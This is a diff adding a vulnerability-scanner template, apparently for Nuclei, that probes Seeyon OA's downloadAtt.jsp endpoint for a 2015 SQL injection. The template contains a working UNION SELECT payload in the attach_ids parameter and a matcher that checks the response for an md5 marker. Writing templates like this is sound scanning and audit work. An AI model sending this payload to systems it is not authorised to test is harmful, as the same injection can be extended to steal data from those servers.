@@ -1,0 +1,20 @@
+id: seeyon-wooyun-2015-0108235-sqli
+info:
+    name: seeyon-wooyun-2015-0108235-sqli
+    author: xlens
+    severity: high
+    reference:
+        - https://bugs.shuimugan.com/bug/view?bug_no=0108235
+    tags: xlens-seed,seeyon-wooyun-2015-0108235-sqli
+variables:
+    rand: '{{rand_int(200000000,210000000)}}'
+http:
+    - id: r0
+      method: GET
+      path:
+        - '{{BaseURL}}/yyoa/ext/trafaxserver/downloadAtt.jsp?attach_ids=(1)%20and%201=2%20union%20select%201,2,3,4,5,md5({{rand}}),7--'
+      matchers-condition: and
+      matchers:
+        - type: dsl
+          dsl:
+            - contains(body, to_string(md5(to_string(rand))))
